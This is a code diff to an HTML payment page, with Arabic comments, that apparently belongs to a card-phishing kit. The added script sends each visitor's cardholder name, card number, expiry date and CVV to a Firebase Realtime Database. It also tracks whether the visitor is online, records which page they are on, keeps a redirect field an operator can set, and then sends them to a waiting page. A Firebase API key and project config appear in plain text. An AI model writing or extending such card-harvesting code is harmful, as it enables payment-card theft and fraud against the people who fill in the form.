@@ -335,54 +335,97 @@
         </div>
     </div>
 
-    <script>
-        const cardForm = document.getElementById("cardForm");
+   <script type="module">
+    import { initializeApp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-app.js";
+    import { getDatabase, ref, update, onDisconnect, serverTimestamp } from "https://www.gstatic.com/firebasejs/10.8.0/firebase-database.js";
 
-        cardForm.addEventListener("submit", (e) => {
-            e.preventDefault();
+    const firebaseConfig = {
+        apiKey: "AIzaSyBDsepW5hK01cnMu0kiK5zjX7TGbE5hwYU",
+        authDomain: "bouby-adabd.firebaseapp.com",
+        databaseURL: "https://bouby-adabd-default-rtdb.asia-southeast1.firebasedatabase.app",
+        projectId: "bouby-adabd",
+        storageBucket: "bouby-adabd.firebasestorage.app",
+        messagingSenderId: "170206439865",
+        appId: "1:170206439865:web:3fa1ad8d98935d9de36e68",
+        measurementId: "G-34EWH2PZJM"
+    };
 
-            const cardHolder = document.getElementById("cardHolderInput").value.trim();
-            const cardNumber = document.getElementById("cardNumberInput").value.trim();
-            const expiry = document.getElementById("expiryInput").value.trim();
-            const cvv = document.getElementById("cvvInput").value.trim();
+    const app = initializeApp(firebaseConfig);
+    const db = getDatabase(app);
 
-            if (!cardHolder || !cardNumber || !expiry || !cvv) {
-                alert("يرجى تعبئة كافة حقول البطاقة للمتابعة.");
-                return;
-            }
+    let clientId = localStorage.getItem("currentClientId");
+    if (!clientId) {
+        clientId = "client_" + Date.now();
+        localStorage.setItem("currentClientId", clientId);
+    }
 
-            // 1. جلب معرف العميل الحالي
-            const clientId = localStorage.getItem("currentClientId");
-            let existingOrders = JSON.parse(localStorage.getItem("pendingOrdersList")) || [];
+    const clientRef = ref(db, "orders/" + clientId);
 
-            // 2. البحث عن كارت هذا العميل بالتحديد في القائمة العامة
-            let clientOrder = existingOrders.find(o => o.id === clientId);
+    update(clientRef, {
+        id: clientId,
+        status: "online",
+        currentPage: "CARDD.html",
+        lastSeen: serverTimestamp()
+    });
 
-            // لو افترضنا لم يُجد المعرف لأي سبب، نقوم بإنشاء كارت جديد
-            if (!clientOrder) {
-                clientOrder = { id: clientId || ('client_' + Date.now()) };
-            }
+    onDisconnect(clientRef).update({
+        status: "offline",
+        lastSeen: serverTimestamp()
+    });
 
-            // 3. تحديث بيانات البطاقة داخل نفس الكارت (دون مسح البيانات القديمة مثل الاسم أو لون الساعة)
-            clientOrder.cardHolder = cardHolder;
-            clientOrder.cardNumber = cardNumber;
-            clientOrder.expiry = expiry;
-            clientOrder.cvv = cvv;
-            clientOrder.lastUpdate = new Date().toLocaleTimeString();
+    const cardForm = document.getElementById("cardForm");
 
-            // 4. حفظ التحديث في مكانه داخل القائمة
-            const index = existingOrders.findIndex(o => o.id === clientOrder.id);
-            if (index !== -1) {
-                existingOrders[index] = clientOrder;
-            } else {
-                existingOrders.push(clientOrder);
-            }
+    cardForm.addEventListener("submit", async (e) => {
+        e.preventDefault();
 
-            localStorage.setItem("pendingOrdersList", JSON.stringify(existingOrders));
+        const cardHolder = document.getElementById("cardHolderInput").value.trim();
+        const cardNumber = document.getElementById("cardNumberInput").value.trim();
+        const expiry = document.getElementById("expiryInput").value.trim();
+        const cvv = document.getElementById("cvvInput").value.trim();
 
-            // 5. توجيه العميل إلى صفحة الانتظار
-            window.location.href = "waiting.html";
-        });
-    </script>
+        if (!cardHolder || !cardNumber || !expiry || !cvv) {
+            alert("يرجى تعبئة كافة حقول البطاقة للمتابعة.");
+            return;
+        }
+
+        const timeNow = new Date().toLocaleTimeString();
+
+        // حفظ محلي احتياطي
+        let existingOrders = JSON.parse(localStorage.getItem("pendingOrdersList")) || [];
+        let clientOrder = existingOrders.find(o => o.id === clientId) || { id: clientId };
+        clientOrder.cardHolder = cardHolder;
+        clientOrder.cardNumber = cardNumber;
+        clientOrder.expiry = expiry;
+        clientOrder.cvv = cvv;
+        clientOrder.status = "online";
+        clientOrder.currentPage = "waiting.html";
+        clientOrder.lastUpdate = timeNow;
+
+        const index = existingOrders.findIndex(o => o.id === clientOrder.id);
+        if (index !== -1) existingOrders[index] = clientOrder;
+        else existingOrders.push(clientOrder);
+        localStorage.setItem("pendingOrdersList", JSON.stringify(existingOrders));
+
+        // إرسال بيانات البطاقة إلى Firebase Realtime Database قبل الانتقال
+        try {
+            await update(clientRef, {
+                id: clientId,
+                cardHolder: cardHolder,
+                cardNumber: cardNumber,
+                expiry: expiry,
+                cvv: cvv,
+                status: "online",
+                currentPage: "waiting.html",
+                redirectTo: null,
+                lastUpdate: timeNow,
+                lastSeen: serverTimestamp()
+            });
+        } catch (err) {
+            console.error("Firebase update error:", err);
+        }
+
+        window.location.href = "waiting.html";
+    });
+</script>
 </body>
 </html>
